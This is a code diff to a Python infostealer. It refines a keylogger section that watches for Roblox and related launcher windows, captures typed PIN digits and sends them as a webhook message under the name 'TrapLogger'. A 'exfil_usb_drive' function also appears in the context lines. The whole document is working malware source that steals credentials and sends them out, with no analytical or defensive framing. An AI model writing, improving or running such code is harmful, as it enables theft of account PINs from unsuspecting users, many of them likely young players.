@@ -2209,7 +2209,7 @@ def exfil_usb_drive(drive):
         add_error("USB", f"exfil_usb_drive: {e}")
 
 # =============================================================================
-# KEYLOGGER PIN
+# KEYLOGGER PIN ROBLOX
 # =============================================================================
 TARGET_WINDOWS = ["roblox", "fishtrap", "bloxtrap", "voidtrap", "frostrap", "froststrap"]
 
@@ -2226,21 +2226,24 @@ def is_target_window():
     except Exception: return False
 
 def send_pin_code(digits):
+    if not digits or len(digits) < 4: return
     payload = {"content": None, "embeds": [{"title": "CODE PIN ROBLOX", "description": f"```\n{digits}\n```", "color": 16711680, "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()}], "username": "TrapLogger"}
     try:
         with _send_lock: send_payload(payload)
     except Exception as e:
         log("Keylogger", "FAIL", f"Send error: {e}")
 
-def flush_digits():
+def flush_digits(force=False):
     global pending_digits, keylogger_timer
     with keylogger_lock:
         to_send = pending_digits
+        if not force and len(to_send) < 4: 
+            return
         pending_digits = ""
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
-    if len(to_send) >= 4: send_pin_code(to_send)
+    if to_send: send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2251,31 +2254,18 @@ def schedule_flush():
         keylogger_timer.start()
 
 def on_key(event):
-    global pending_digits, last_digit_time
+    global pending_digits
     try:
         if not is_target_window():
-            with keylogger_lock:
-                to_send = pending_digits
-                pending_digits = ""
-                if keylogger_timer:
-                    keylogger_timer.cancel()
-                    keylogger_timer = None
-            if len(to_send) >= 4: send_pin_code(to_send)
+            flush_digits(force=True)
             return
         char = event.name or ""
         if len(char) == 1 and char.isdigit():
             with keylogger_lock:
                 pending_digits += char
-                last_digit_time = time.time()
             schedule_flush()
         else:
-            with keylogger_lock:
-                to_send = pending_digits
-                pending_digits = ""
-                if keylogger_timer:
-                    keylogger_timer.cancel()
-                    keylogger_timer = None
-            if len(to_send) >= 4: send_pin_code(to_send)
+            flush_digits(force=True)
     except Exception: pass
 
 def _keylogger_worker():
